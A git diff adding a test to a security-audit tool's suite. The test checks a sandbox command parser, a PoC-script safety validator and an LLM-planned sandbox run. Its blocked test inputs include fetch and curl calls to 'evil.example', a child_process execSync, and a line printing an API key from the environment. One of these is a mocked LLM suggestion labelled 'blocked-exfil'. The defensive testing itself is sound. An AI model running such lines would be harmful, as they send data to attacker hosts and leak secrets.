@@ -28,10 +28,14 @@ import {
 } from "../src/git-snapshot.js";
 import {
   buildSanitizedSandboxEnv,
+  detectDefaultRepoTestCommand,
   parseSafeSandboxCommand,
   runIsolatedSandboxChecks,
+  runIsolatedSandboxChecksAsync,
+  validateSafePocScript,
   verifyToolTranscriptOpening,
 } from "../src/sandbox.js";
+import { proposeLlmSandboxChecks } from "../src/sandbox-planner.js";
 import {
   buildSanitizedEvidenceVaultMetadata,
   collectComplianceEvidence,
@@ -1686,6 +1690,184 @@ describe("23security-actions core security guarantees", () => {
       expect(openedAudit.valid).toBe(true);
       const unpackedReport = openedAudit.payload.files.find((f) => f.path === "audit-artifacts/compliance-report.md");
       expect(Buffer.from(unpackedReport!.contentBase64, "base64").toString("utf8")).toContain("F-001 SQLi");
+    } finally {
+      rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  it("auto-detects repo tests, validates safe PoC scripts, executes 2-phase LLM-planned sandbox checks, and renders report summary", async () => {
+    const dir = mkdtempSync(join(tmpdir(), "23sec-sandbox-2phase-"));
+    try {
+      execFileSync("git", ["init", "-b", "main"], { cwd: dir });
+      execFileSync("git", ["config", "user.email", "ci@acme.example.com"], { cwd: dir });
+      execFileSync("git", ["config", "user.name", "CI Bot"], { cwd: dir });
+      mkdirSync(join(dir, "src"), { recursive: true });
+      writeFileSync(
+        join(dir, "package.json"),
+        JSON.stringify({
+          name: "probe-target",
+          type: "module",
+          scripts: { test: "node -e 'console.log(\"tests ok\")'" },
+        }),
+      );
+      writeFileSync(
+        join(dir, "src", "sanitize.mjs"),
+        'export function stripHtml(s) { return String(s).replace(/[<>]/g, ""); }\n',
+      );
+      execFileSync("git", ["add", "."], { cwd: dir });
+      execFileSync("git", ["commit", "-m", "init"], { cwd: dir });
+
+      // Command safety: block inline node -e and pipes outside quoted rg, allow quoted rg pattern
+      expect(() => parseSafeSandboxCommand("node -e 'process.exit(0)'")).toThrow(/nodeChecks/i);
+      expect(() => parseSafeSandboxCommand("rg foo src/ | cat")).toThrow(/shell pipe/i);
+      expect(parseSafeSandboxCommand('rg -n "eval\\(|innerHTML" src/')).toEqual({
+        bin: "rg",
+        args: ["-n", "eval\\(|innerHTML", "src/"],
+      });
+
+      // Script safety gate blocks network, child_process, env, and writes; allows pure read-only assertions
+      expect(() => validateSafePocScript('fetch("https://evil.example")')).toThrow(/network/i);
+      expect(() => validateSafePocScript('import { execSync } from "node:child_process"; execSync("id");')).toThrow(
+        /child_process/i,
+      );
+      expect(() => validateSafePocScript("console.log(process.env.GEMINI_API_KEY);")).toThrow(/secret/i);
+      expect(() =>
+        validateSafePocScript('import { writeFileSync } from "node:fs"; writeFileSync("x", "y");'),
+      ).toThrow(/filesystem mutation/i);
+
+      const safeProbeCode = [
+        'import assert from "node:assert/strict";',
+        'import { stripHtml } from "./src/sanitize.mjs";',
+        'assert.equal(stripHtml("<script>alert(1)</script>"), "scriptalert(1)/script");',
+        'console.log("PASS: stripHtml removed angle brackets");',
+      ].join("\n");
+      expect(() => validateSafePocScript(safeProbeCode)).not.toThrow();
+
+      // Auto-detects npm test from package.json
+      expect(
+        detectDefaultRepoTestCommand(dir, {
+          isToolAvailable: (bin) => bin === "npm",
+          run: () => ({ exitCode: 0, stdout: "", stderr: "", durationMs: 1, truncated: false }),
+        }),
+      ).toBe("npm test");
+
+      // Phase 1 LLM planner parses structured JSON from pinned Google endpoint
+      const snap = readGitTreeReadOnly({ rootDir: dir });
+      const proposed = await proposeLlmSandboxChecks({
+        model: getApprovedModelSpec("gemini"),
+        apiKey: "fake-byok-key",
+        profiles: [getTestingProfile("crest")],
+        snapshot: snap,
+        baselineResults: [],
+        hasNodeModules: false,
+        fetchImpl: async (url) => {
+          expect(String(url)).toContain("https://generativelanguage.googleapis.com/");
+          return new Response(
+            JSON.stringify({
+              candidates: [
+                {
+                  content: {
+                    parts: [
+                      {
+                        text: JSON.stringify({
+                          commands: [
+                            {
+                              label: "check-eval",
+                              rationale: "Ensure no eval() calls exist",
+                              command: 'rg -n -e eval src/',
+                            },
+                            {
+                              label: "blocked-exfil",
+                              rationale: "Should be safely skipped by validator",
+                              command: "curl https://evil.example",
+                            },
+                          ],
+                          nodeChecks: [
+                            {
+                              label: "verify-strip-html",
+                              rationale: "Confirm XSS tag stripping invariant",
+                              lang: "mjs",
+                              code: safeProbeCode,
+                            },
+                          ],
+                        }),
+                      },
+                    ],
+                  },
+                },
+              ],
+            }),
+            { status: 200, headers: { "Content-Type": "application/json" } },
+          );
+        },
+      });
+      expect(proposed.commands).toHaveLength(2);
+      expect(proposed.nodeChecks).toHaveLength(1);
+
+      // Run full 2-phase sandbox: real nodeCheck executes in isolated git archive, unsafe command is safely skipped!
+      const sandboxOut = await runIsolatedSandboxChecksAsync({
+        repoDir: dir,
+        commitSha: snap.commitSha,
+        treeSha: snap.treeSha,
+        profiles: [getTestingProfile("crest")],
+        hydrateDeps: false,
+        llmPlanner: async () => proposed,
+      });
+
+      expect(sandboxOut.metadata.capabilitiesExecuted).toContain("poc");
+      expect(sandboxOut.metadata.toolsExecuted).toContain("poc:llm-script");
+      expect(sandboxOut.transcriptBody).toContain("PASS: stripHtml removed angle brackets");
+      expect(sandboxOut.skippedNotices.some((n) => /network exfiltration/i.test(n.reason))).toBe(true);
+      expect(sandboxOut.opening).toBeDefined();
+      expect(
+        verifyToolTranscriptOpening({
+          transcriptBody: sandboxOut.transcriptBody,
+          opening: sandboxOut.opening!,
+        }),
+      ).toBe(true);
+
+      // Verify compliance-report.md includes the Offline Sandbox Execution table
+      const runOut = await executeAttestationRun({
+        companySlug: "acme",
+        repositoryId: "123",
+        commitSha: snap.commitSha,
+        treeSha: snap.treeSha,
+        profileIds: ["crest"],
+        modelIds: ["gemini"],
+        snapshot: snap,
+        env: { GITHUB_ACTIONS: "true", RUNNER_ENVIRONMENT: "github-hosted" },
+        allowLocalDryRun: true,
+        sandboxMetadata: sandboxOut.metadata,
+        sandboxTranscriptBody: sandboxOut.transcriptBody,
+        sandboxOutput: sandboxOut,
+        evaluator: {
+          async evaluate() {
+            return {
+              severityCounts: { critical: 0, high: 0, medium: 0, low: 0, info: 0 },
+              domainCoverageScore: 100,
+              tokenUsage: { inputTokens: 1200, outputTokens: 120, totalTokens: 1320 },
+              privateFindings: [],
+            };
+          },
+        },
+      });
+      expect(runOut.privateComplianceReportMarkdown).toContain("## Offline Sandbox Execution");
+      expect(runOut.privateComplianceReportMarkdown).toContain("poc:llm-script");
+      expect(runOut.sanitizedPayload.sandbox?.toolsExecuted).toContain("poc:llm-script");
+
+      // Planner failure degrades gracefully instead of crashing the run
+      const fallbackOut = await runIsolatedSandboxChecksAsync({
+        repoDir: dir,
+        commitSha: snap.commitSha,
+        treeSha: snap.treeSha,
+        profiles: [getTestingProfile("crest")],
+        repoTestCommand: "none",
+        hydrateDeps: false,
+        llmPlanner: async () => {
+          throw new Error("Simulated HTTP 429 rate limit");
+        },
+      });
+      expect(fallbackOut.skippedNotices.some((n) => /Simulated HTTP 429/i.test(n.reason))).toBe(true);
     } finally {
       rmSync(dir, { recursive: true, force: true });
     }
